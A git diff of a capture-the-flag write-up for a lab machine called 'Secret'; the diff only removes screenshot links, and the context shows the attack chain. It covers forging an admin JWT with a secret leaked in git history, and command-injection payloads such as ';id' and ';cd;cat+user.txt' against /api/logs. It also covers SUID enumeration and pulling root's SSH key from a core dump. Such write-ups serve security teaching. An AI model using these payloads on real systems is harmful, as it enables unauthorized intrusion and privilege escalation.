@@ -56,8 +56,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 15.51 seconds
 ```
 
-![DUMB Docs web application on port 80](../../../screenshots/secret-homepage.png)
-
 ### Task 1
 
 **Which software is listening on port 80?**
@@ -75,8 +73,6 @@ Nmap done: 1 IP address (1 host up) scanned in 15.51 seconds
 **The source code for the site includes which folder that is associated with repositories?**
 
 With `Ctrl + U`, view the source of the website: at line 223 we find a download path, `/download/files.zip`.
-
-![Page source showing the /download/files.zip archive link](../../../screenshots/secret-source-download.png)
 
 Download the file, extract it, and inspect its contents to find the `.git` directory.
 
@@ -226,8 +222,6 @@ Content-Length: 75                   Content-Length: 17
                                      {"user":"joseph"}
 ```
 
-![Registering a new user via POST /api/user/register](../../../screenshots/secret-register.png)
-
 After creating an account, then we login:
 
 ```http
@@ -255,8 +249,6 @@ Content-Length: 56                   charset=utf-8
                                      So215pnNZ8LD0CCx4Ny8n08rLwC61KRs
 ```
 
-![Logging in via POST /api/user/login to obtain an auth-token JWT](../../../screenshots/secret-login-jwt.png)
-
 Having got our JWT, when we run it on `/api/priv` it returns our account role and desc:
 
 ```http
@@ -274,8 +266,6 @@ haWwuY29tIiwiaWF0IjoxNzk2OTA5NjgyfQ  r","desc":"joseph"}}
 .-d7nCUdI6QoSo215pnNZ8LD0CCx4Ny8n08
 rLwC61KRs
 ```
-
-![Checking role on /api/priv with the normal user JWT](../../../screenshots/secret-priv-user.png)
 
 When we visit `jwt.io` and input our JWT to view its structure, we see:
 
@@ -299,8 +289,6 @@ When we visit `jwt.io` and input our JWT to view its structure, we see:
 }
 ```
 
-![Inspecting the JWT header and payload on jwt.io](../../../screenshots/secret-jwt-decode.png)
-
 Now let's forge our own JWT using the secret we recovered from the git history:
 
 ```console
@@ -322,8 +310,6 @@ index fb6f587..31db370 100644
 
 On `jwt.io`, we head to the `JWT Encoder` section, add our current token, replace the name with `theadmin` and enter the secret in the secret input.
 
-![Forging an admin JWT with name set to theadmin and the leaked TOKEN_SECRET](../../../screenshots/secret-jwt-forge.png)
-
 Having got a new token, we test it on the `/api/priv` endpoint:
 
 ```http
@@ -344,8 +330,6 @@ RrLHnPB60N4
 
 We can see it returned role as `admin` and name as `theadmin`.
 
-![Verifying admin access on /api/priv with the forged JWT](../../../screenshots/secret-priv-admin.png)
-
 Then we test the new JWT on `/api/logs`:
 
 ```http
@@ -364,19 +348,13 @@ J9.5dP6LL__s9Kz39fxxbhWf4G5_t-ZZphz  fined"}
 RrLHnPB60N4
 ```
 
-![Testing the forged JWT on /api/logs returning HTTP 500](../../../screenshots/secret-logs-error.png)
-
 We get a 500 internal server error. Knowing the `/logs` endpoint is vulnerable to injection, we try some commands:
 
 `GET /api/logs?file=;id` returns `"80bf34c fixed typos 🎉\n0c75212 now we can view logs from server 😃\nab3e953 Added the codes\nuid=1000(dasith) gid=1000(dasith) groups=1000(dasith)\n"`, showing our injection works.
 
-![Command injection on /api/logs executing id as dasith](../../../screenshots/secret-logs-id.png)
-
 `GET /api/logs?file=;pwd` tells us we're in `/home/dasith/local-web`.
 
 `GET /api/logs?file=;cd;cat+user.txt` changes to the home directory (`cd`) and prints the user flag (`cat+user.txt`):
-
-![Reading user.txt via command injection on /api/logs](../../../screenshots/secret-user-flag.png)
 
 **Answer:** `b936…8a12`
 
@@ -420,8 +398,6 @@ dasith@secret:~/local-web$ find / -perm -u=s 2> /dev/null
 /opt/count
 /snap/snapd/13640/usr/lib/snapd/snap-confine
 ```
-
-![Reverse shell as dasith and SUID enumeration finding /opt/count](../../../screenshots/secret-suid-count.png)
 
 **Answer:** `/opt/count`
 
@@ -510,8 +486,6 @@ ELIFCORE
 [SSH key redacted]
 ```
 
-![Root OpenSSH private key extracted from the /opt/count core dump](../../../screenshots/secret-core-ssh-key.png)
-
 **Locally:**
 
 ```console
@@ -526,5 +500,3 @@ root.txt  snap
 root@secret:~# cat root.txt
 18b3…fc36
 ```
-
-![You have solved Secret](../../../screenshots/secret-solved.png)
